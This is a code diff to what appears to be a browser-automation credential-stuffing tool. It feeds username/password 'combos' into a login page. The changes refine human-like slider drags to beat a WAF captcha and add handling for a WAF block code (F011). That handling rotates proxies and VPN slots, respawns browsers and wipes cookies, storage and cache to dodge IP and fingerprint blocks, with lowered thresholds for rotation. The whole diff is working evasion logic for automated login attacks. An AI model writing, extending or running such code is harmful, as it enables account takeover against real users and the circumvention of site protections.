@@ -2940,10 +2940,10 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
                 await _win_hr_sleep(R(0.015, 0.030))
                 await page.mouse.down()
                 await _win_hr_sleep(R(0.025, 0.045) if _PLAT['is_win'] else R(0.030, 0.055))
-                dsteps = (random.randint(14, 18) if fast else random.randint(18, 22)) if _PLAT['is_win'] else (random.randint(18, 21) if fast else random.randint(20, 24))
+                dsteps = (random.randint(14, 18) if fast else random.randint(18, 22)) if _PLAT['is_win'] else (random.randint(24, 28) if fast else random.randint(26, 30))
                 arc_amp = R(-4.5, 4.5)
                 span_x = (sx + dist) - tx_end
-                total_target = (R(0.42, 0.56) if fast else R(0.52, 0.68)) if _PLAT['is_win'] else (R(0.52, 0.64) if fast else R(0.62, 0.76))
+                total_target = (R(0.42, 0.56) if fast else R(0.52, 0.68)) if _PLAT['is_win'] else (R(0.85, 1.05) if fast else R(0.95, 1.15))
                 t_drag0 = time.perf_counter()
                 for i in range(1, dsteps + 1):
                     t = i / dsteps
@@ -2953,6 +2953,7 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
                     rem = (t_drag0 + total_target * t) - time.perf_counter()
                     if rem > 0.001:
                         await _win_hr_sleep(rem)
+                await page.mouse.move(tx_end + span_x, ty_end)
                 await _win_hr_sleep(R(0.020, 0.040))
                 await page.mouse.up()
                 return True
@@ -3116,6 +3117,8 @@ async def _try_refresh_slider(page, stuck_right: bool = False) -> dict | None:
     return refreshed_box
 
 async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> bool:
+    with contextlib.suppress(Exception):
+        page._waf_f011 = False
     if _USING_PATCHRIGHT:
         with contextlib.suppress(Exception):
             await page.evaluate(_DISMISS_NOTICE_JS)
@@ -3278,13 +3281,17 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             still = True
             t001_seen = False
             if _USING_PATCHRIGHT and not verdict_q and not ver_req_evt.is_set():
-                # Only skip wait if verify.captcha never fired and knob snapped back left.
+                # Only skip wait if verify.captcha never fired and knob snapped back left or stopped >12px short of target.
                 await asyncio.sleep(0.25 if _PLAT['is_win'] else 0.45)
                 if not verdict_q and not ver_req_evt.is_set():
                     try:
                         _b_post = await page.evaluate(_SLIDER_BOX_JS)
                         _st_post = await page.evaluate(_SLIDER_STATE_JS)
-                        if _b_post and _st_post and _st_post.get('vis') and not _st_post.get('failed') and (_b_post['x'] - _b_post['tx']) < 15:
+                        _short_x = _b_post and _st_post and _st_post.get('vis') and not _st_post.get('failed') and (
+                            (_b_post['x'] - _b_post['tx']) < 15
+                            or (_b_post.get('mt') and (_b_post['tx'] + _b_post['mt'] - _b_post['x']) > 12)
+                        )
+                        if _short_x:
                             await asyncio.sleep(0.15 if _PLAT['is_win'] else 0.25)
                             if not verdict_q and not ver_req_evt.is_set():
                                 mult = _next_mult(mult)
@@ -3303,6 +3310,9 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                 if vcode and (vcode.startswith('F') or vcode == 'FAIL'):
                     still = True
                     mult = _next_mult(mult, vcode)
+                    if vcode == 'F011':
+                        with contextlib.suppress(Exception):
+                            page._waf_f011 = True
                     break
                 if vcode == 'T001' and not t001_seen:
                     t001_seen = True
@@ -3346,6 +3356,8 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                     p_out(f"  {c(GREEN)}→ slider solved ✓{W}")
                 print_progress()
                 return True
+            if getattr(page, '_waf_f011', False):
+                break
             if not verdict_q:
                 mult = _next_mult(mult)
     finally:
@@ -5311,7 +5323,11 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 await page.wait_for_selector('input[type="password"]', timeout=3500)
             except Exception:
                 _eff_drag_lock = drag_lock or waf_lock
+                with contextlib.suppress(Exception):
+                    page._waf_f011 = False
                 ok_w = await solve_waf(page, ctx, drag_lock=_eff_drag_lock, bring_front=bring_front)
+                if not ok_w and getattr(page, '_waf_f011', False):
+                    return 'WAF', {'message': 'waf_f011', 'waf_f011': True}
                 if not ok_w or LOGIN_PAGE.split('?', 1)[0] not in (page.url or ''):
                     await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
                 try:
@@ -5642,8 +5658,12 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 resp_event.clear()
                 api_result["had_waf"] = False
                 _eff_drag_lock = drag_lock or waf_lock
+                with contextlib.suppress(Exception):
+                    page._waf_f011 = False
                 ok_waf = await solve_waf(page, ctx, drag_lock=_eff_drag_lock, bring_front=bring_front)
                 if not ok_waf:
+                    if getattr(page, '_waf_f011', False):
+                        return 'WAF', {'message': 'waf_f011', 'waf_f011': True}
                     slider_solve_failed = True
                     break
                 # Check NEW response that may have arrived during solve_waf
@@ -7528,7 +7548,7 @@ def _should_rotate_waf_ctx(did_vpn: bool, hard_waf: bool, ctx_waf_hits: int, acc
     return bool(
         did_vpn
         or hard_waf
-        or ctx_waf_hits >= 4
+        or ctx_waf_hits >= 2
         or acct_retries >= 3
     )
 
@@ -7626,6 +7646,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     ctx_vpn_epoch    = 0
     slider_cleared   = False
     ctx_counted      = False
+    ctx_count        = 0
     _last_ctx_err    = ''
     _acct_retries    = acct_retries if acct_retries is not None else {}
 
@@ -7704,6 +7725,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     def _can_hotswap_cdp(force_respawn: bool = False) -> bool:
         # Allow warm CDP reuse when local proxy bridge is owned so update_slot closes stale tunnels cleanly.
         if (not _use_cdp_def) or force_respawn:
+            return False
+        if ctx_count >= 25:
             return False
         if browser_state is not None and browser_state.get('force_recycle'):
             return False
@@ -7798,7 +7821,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
     async def open_context_and_page(max_attempts: int = 0, rotate_ip: bool = False, force_respawn: bool = False, rotate_reason: str = '') -> bool:
         """Open a new context (or hot-swap proxy in-place on living Chrome CDP) + navigate to login page."""
-        nonlocal worker_epoch, ctx_vpn_epoch, ctx, owned_cdp_b, owned_bridge_ref, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv, _last_ctx_err
+        nonlocal worker_epoch, ctx_vpn_epoch, ctx, owned_cdp_b, owned_bridge_ref, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, ctx_count, cur_browser, held_proxy_srv, _last_ctx_err
         if max_attempts <= 0:
             max_attempts = 2 if is_metered_slot else 4
         prev_pk = _proxy_key(cur_proxy_info) if cur_proxy_info else None
@@ -8104,6 +8127,25 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 _did_hotswap = False
                 if _hotswap_mode and _can_hotswap_cdp():
                     _hs_ok = True
+                    # Clear origin storage/cookies/cache via CDP BEFORE leaving origin for about:blank.
+                    if hasattr(ctx, 'new_cdp_session'):
+                        with contextlib.suppress(Exception):
+                            _hs_cdp = getattr(pages[0], '_net_cdp', None) or getattr(pages[0], '_doc_cdp', None)
+                            _hs_cdp_owned = _hs_cdp is None
+                            if _hs_cdp_owned:
+                                _hs_cdp = await asyncio.wait_for(ctx.new_cdp_session(pages[0]), timeout=3.0)
+                            try:
+                                _origin = '/'.join(LOGIN_PAGE.split('/', 3)[:3])
+                                await asyncio.wait_for(_hs_cdp.send('Storage.clearDataForOrigin', {'origin': _origin, 'storageTypes': 'all'}), timeout=3.0)
+                                await asyncio.wait_for(_hs_cdp.send('Network.clearBrowserCookies'), timeout=3.0)
+                                await asyncio.wait_for(_hs_cdp.send('Network.clearBrowserCache'), timeout=3.0)
+                            finally:
+                                if _hs_cdp_owned:
+                                    with contextlib.suppress(Exception):
+                                        await _hs_cdp.detach()
+                    if hasattr(ctx, 'clear_cookies'):
+                        with contextlib.suppress(Exception):
+                            await asyncio.wait_for(ctx.clear_cookies(), timeout=5.0)
                     if PROXY_ENABLED:
                         _pb_obj, _pb_port, _pb_slot = owned_bridge_ref
                         _px_conf_hs = ctx_opts['proxy']
@@ -8120,16 +8162,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             if (not _is_metered_slot_url(_px_conf_hs)) or _pb_obj is not _METER_PROXY or _su_hs not in _pb_obj._slots or not _same_m_slot:
                                 _hs_ok = False
                     if _hs_ok:
-                        if hasattr(ctx, 'clear_cookies'):
-                            await asyncio.wait_for(ctx.clear_cookies(), timeout=5.0)
-                        with contextlib.suppress(Exception):
-                            await asyncio.wait_for(
-                                pages[0].evaluate("() => { try { localStorage.clear(); } catch(_) {} try { sessionStorage.clear(); } catch(_) {} }"),
-                                timeout=3.0,
-                            )
                         await _goto_login_and_prep(pages[0])
                         ctx_vpn_epoch = vpn_coord.epoch if vpn_coord else 0
                         stats['proxy_ctx'] += 1
+                        ctx_count += 1
                         _did_hotswap = True
                     else:
                         _hotswap_mode = False
@@ -8162,6 +8198,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     cdp_b = await launch_browser_smart(**_launch_kw)
                     t_ctx0 = time.monotonic()
                     owned_cdp_b = cdp_b
+                    ctx_count = 1
                     b = cur_browser = cdp_b
                     if browser_state is not None:
                         browser_state['force_recycle'] = False
@@ -8335,8 +8372,20 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         if not has_pwd:
             _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs, cdp_per_worker=_use_cdp_def)
             _eff_dlk = (_get_win_fill_lock() if (_PLAT.get('is_win') and _use_bf) else _mlk) if _use_lk else None
+            with contextlib.suppress(Exception):
+                p0._waf_f011 = False
             if not await solve_waf(p0, ctx, drag_lock=_eff_dlk, bring_front=_use_bf):
-                _last_ctx_err = 'solve_waf_false'
+                if getattr(p0, '_waf_f011', False):
+                    stats['waf'] += 1
+                    _PERF.on_outcome('WAF', 0.0)
+                    _last_ctx_err = 'waf_f011'
+                    if cur_proxy_info:
+                        pk_init = _proxy_key(cur_proxy_info)
+                        _PROXY_FAILS[pk_init] = _PROXY_FAILS.get(pk_init, 0) + 5
+                        if not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
+                            _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_f011')
+                else:
+                    _last_ctx_err = 'solve_waf_false'
                 return False
             try:
                 await p0.wait_for_selector('input[type="password"]', timeout=4000)
@@ -8353,8 +8402,20 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             }""")
             _use_lk2, _use_bf2 = _needs_browser_drag_lock(shared_browser, n_tabs, cdp_per_worker=_use_cdp_def)
             _eff_dlk2 = (_get_win_fill_lock() if (_PLAT.get('is_win') and _use_bf2) else _mlk) if _use_lk2 else None
+            with contextlib.suppress(Exception):
+                p0._waf_f011 = False
             if has_slider and not await solve_waf(p0, ctx, drag_lock=_eff_dlk2, bring_front=_use_bf2):
-                _last_ctx_err = 'recheck_slider_false'
+                if getattr(p0, '_waf_f011', False):
+                    stats['waf'] += 1
+                    _PERF.on_outcome('WAF', 0.0)
+                    _last_ctx_err = 'waf_f011'
+                    if cur_proxy_info:
+                        pk_init = _proxy_key(cur_proxy_info)
+                        _PROXY_FAILS[pk_init] = _PROXY_FAILS.get(pk_init, 0) + 5
+                        if not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
+                            _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_f011')
+                else:
+                    _last_ctx_err = 'recheck_slider_false'
                 return False
         except Exception as _sl_e:
             _last_ctx_err = f'slider_eval:{str(_sl_e)[:24]}'
@@ -8399,7 +8460,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 return False
             seen_ep = vpn_coord.epoch if vpn_coord else 0
             try:
-                if await asyncio.wait_for(open_context_and_page(rotate_ip=(rotate_ip or t > 0), force_respawn=(force_respawn and t == 0), rotate_reason=(rotate_reason or ('bad' if t > 0 else ''))), timeout=90.0):
+                _eff_rot_r = (_last_ctx_err if (t > 0 and _last_ctx_err in ('waf_ip_blocked', 'waf_f011')) else (rotate_reason or ('bad' if t > 0 else '')))
+                _eff_respawn = bool((force_respawn and t == 0) or (t > 0 and _last_ctx_err in ('waf_ip_blocked', 'waf_f011')))
+                if await asyncio.wait_for(open_context_and_page(rotate_ip=(rotate_ip or t > 0), force_respawn=_eff_respawn, rotate_reason=_eff_rot_r), timeout=90.0):
                     if await asyncio.wait_for(ensure_slider_cleared(), timeout=50.0):
                         return True
                     if vpn_coord and t >= (tries - 1):
@@ -8877,26 +8940,29 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             pk = _proxy_key(cur_proxy_info)
                             _is_px_exh = bool(res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED'))
                             _is_waf_blk = (err_msg == 'waf_ip_blocked')
+                            _is_waf_f011 = (err_msg == 'waf_f011') or bool(res_data.get('waf_f011'))
                             if _is_waf_blk:
                                 stats['waf'] += 1
                                 stats['waf_blocked'] += 1
                                 _PERF.on_outcome('WAF_BLK', 0.0)
                                 _PERF.record_stall('waf_blk', 2.0)
-                            _is_hard_waf = (err_msg == 'waf_challenge_unsolved') and (ctx_waf_hits >= 4 or _PROXY_WAF_STREAK.get(pk, 0) >= 3)
+                            _is_hard_waf = (err_msg == 'waf_challenge_unsolved') and (ctx_waf_hits >= 2 or _PROXY_WAF_STREAK.get(pk, 0) >= 2)
                             _is_px_tr = _is_px_exh or (_ret_pfx == '__px:')
-                            _bump = 5 if _is_waf_blk else (3 if (_is_px_exh or _is_hard_waf) else 1)
+                            _bump = 5 if (_is_waf_blk or _is_waf_f011) else (3 if (_is_px_exh or _is_hard_waf) else 1)
                             _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + _bump
-                            _rot_thr = 3 if (_is_px_tr or _is_waf_blk or _is_hard_waf) else 5
+                            _rot_thr = 3 if (_is_px_tr or _is_waf_blk or _is_waf_f011 or _is_hard_waf) else 5
                             if _PROXY_FAILS[pk] >= _rot_thr and not _is_metered_slot_url(cur_proxy_info):
-                                if ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if _is_waf_blk else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
-                                    _rot_reason = 'waf_blocked' if _is_waf_blk else ('waf' if kind in ('WAF', 'RATE') else 'bad')
+                                if ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if (_is_waf_blk or _is_waf_f011) else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
+                                    _rot_reason = 'waf_blocked' if _is_waf_blk else ('waf_f011' if _is_waf_f011 else ('waf' if kind in ('WAF', 'RATE') else 'bad'))
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_exh, reason=_rot_reason)
                         if _bo_405_s > 0.0:
                             await asyncio.sleep(_bo_405_s)
                         if kind in ('WAF', 'RATE') or res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED', 'timeout_waiting_response') or any(k in err_msg for k in ('TUNNEL', 'PROXY', 'CONNECTION_FAILED')):
                             try:
-                                _rec_r = 'waf_blocked' if err_msg == 'waf_ip_blocked' else ('waf' if kind in ('WAF', 'RATE') else 'bad')
-                                await _recover_ctx(my_gen, 'rotate', rotate_reason=_rec_r)
+                                _is_waf_f011_ex = (err_msg == 'waf_f011') or bool(res_data.get('waf_f011'))
+                                _is_hard_ex = (err_msg == 'waf_challenge_unsolved') and (ctx_waf_hits >= 2 or (cur_proxy_info and _PROXY_WAF_STREAK.get(_proxy_key(cur_proxy_info), 0) >= 2))
+                                _rec_r = 'waf_blocked' if err_msg == 'waf_ip_blocked' else ('waf_f011' if _is_waf_f011_ex else ('waf' if kind in ('WAF', 'RATE') else 'bad'))
+                                await _recover_ctx(my_gen, 'rotate', rotate_reason=_rec_r, force_respawn=(err_msg == 'waf_ip_blocked' or _is_waf_f011_ex or _is_hard_ex))
                             except Exception:
                                 pass
                         break
@@ -8907,9 +8973,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             ctx_waf_hits += 1
                             ctx_ok_streak = 0
                         _is_waf_blk = (err_msg == 'waf_ip_blocked')
+                        _is_waf_f011 = (err_msg == 'waf_f011') or bool(res_data.get('waf_f011'))
                         _slot_waf_streak = (_PROXY_WAF_STREAK.get(_proxy_key(cur_proxy_info), 0) + 1) if cur_proxy_info else 0
                         _hard_waf = (err_msg == 'waf_challenge_unsolved') and (
-                            ctx_waf_hits >= 4 or _acct_retries[retry_key] >= 3 or _slot_waf_streak >= 3
+                            ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 3 or _slot_waf_streak >= 2
                         )
                         _is_post_405 = (err_msg == 'waf_post_405')
                         _repeat_405 = False
@@ -8936,25 +9003,30 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
                                 else:
                                     _waf_blk_deferred = True
+                            elif _is_waf_f011:
+                                _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 5
+                                _PROXY_WAF_STREAK[pk] = 0
+                                if (not _is_metered_slot_url(cur_proxy_info)) and (_usable_gw_slot_count(pool) > 1 or _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk])):
+                                    _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_f011')
                             elif _hard_waf:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
                                 if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
                             elif _is_post_405:
-                                _repeat_405 = (ctx_waf_hits >= 4 or _acct_retries[retry_key] >= 3 or _PROXY_WAF_STREAK[pk] >= 3)
+                                _repeat_405 = (ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 3 or _PROXY_WAF_STREAK[pk] >= 3)
                                 if _repeat_405:
                                     _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
                                     if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
                                         _PROXY_WAF_STREAK[pk] = 0
                                         _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
-                            elif ctx_waf_hits >= 4 or _acct_retries[retry_key] >= 3 or _PROXY_WAF_STREAK[pk] >= 4:
+                            elif ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 3 or _PROXY_WAF_STREAK[pk] >= 2:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
-                                if (_PROXY_FAILS[pk] >= 4 or _PROXY_WAF_STREAK[pk] >= 4) and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
+                                if (_PROXY_FAILS[pk] >= 4 or _PROXY_WAF_STREAK[pk] >= 2) and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
                         did_vpn = (await vpn_coord.on_waf_or_rate(seen_vpn_ep, 'WAF', browser_state, stats)) if (vpn_coord and _acct_retries[retry_key] in (1, 3)) else False
-                        waf_mode = 'rotate' if _should_rotate_waf_ctx(did_vpn, (_hard_waf or _is_waf_blk or _repeat_405), ctx_waf_hits, _acct_retries[retry_key], len(pool)) else 'waf_refresh'
+                        waf_mode = 'rotate' if _should_rotate_waf_ctx(did_vpn, (_hard_waf or _is_waf_blk or _is_waf_f011 or _repeat_405), ctx_waf_hits, _acct_retries[retry_key], len(pool)) else 'waf_refresh'
                         # Throttle reopening Chrome on a held 405-blocked lone slot while awaiting rotation/recovery
                         if _waf_blk_deferred and len(pool) > 1 and not _VPNPOOL_CFG.get('api_lease_dead'):
                             if _has_gw_slot_in_state(pool, rotating=True, dead=False):
@@ -8968,7 +9040,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     await asyncio.sleep(0.25)
                             else:
                                 await asyncio.sleep(2.5)
-                        if not await _recover_ctx(my_gen, waf_mode, target_tab=tab_idx, rotate_reason=('waf_blocked' if _is_waf_blk else 'waf'), force_respawn=_is_waf_blk):
+                        _waf_rot_reason = 'waf_blocked' if _is_waf_blk else ('waf_f011' if _is_waf_f011 else 'waf')
+                        if not await _recover_ctx(my_gen, waf_mode, target_tab=tab_idx, rotate_reason=_waf_rot_reason, force_respawn=(_is_waf_blk or _hard_waf or _is_waf_f011)):
                             raise RuntimeError(f"w{wid}_waf_rec:{_last_ctx_err}")
                         break
                     elif _should_req:
@@ -9376,8 +9449,8 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
                 best_n = max(best_n, min(2, _wsl_cap))
             best_n = min(best_n, _wsl_cap)
             headroom_max = min(safe_cap, _wsl_cap, max(headroom_max, best_n))
-    # Multi-tab (2-tab): for cdp_per_worker prefer 1 tab/Chrome when >=2 isolated contexts are viable (eliminates LOCK 10%, bring_front, 2x WAF/IP)
-    _can_two_t = bool(choose_two_tab and t1_js <= 200.0 and last_steal < 6.0 and avail_mb >= 1400)
+    # Multi-tab (2-tab): disable 2-tab on <=4 vCPU Linux (CPU/IPC stalls hurt slider timing), and for cdp_per_worker prefer 1 tab/Chrome when >=2 contexts fit
+    _can_two_t = bool(choose_two_tab and not (not _PLAT.get('is_win') and cpus <= 4.0) and t1_js <= 200.0 and last_steal < 6.0 and avail_mb >= 1400)
     two_t = False if (cdp_per_worker and best_n >= 2) else _can_two_t
     steal_str = f" steal:{last_steal:.0f}%" if last_steal >= 1.0 else ""
     tier = "slow/oversub" if (t1_js >= 250.0 or last_steal >= 10.0) else ("medium" if t1_js >= 175.0 else "fast")
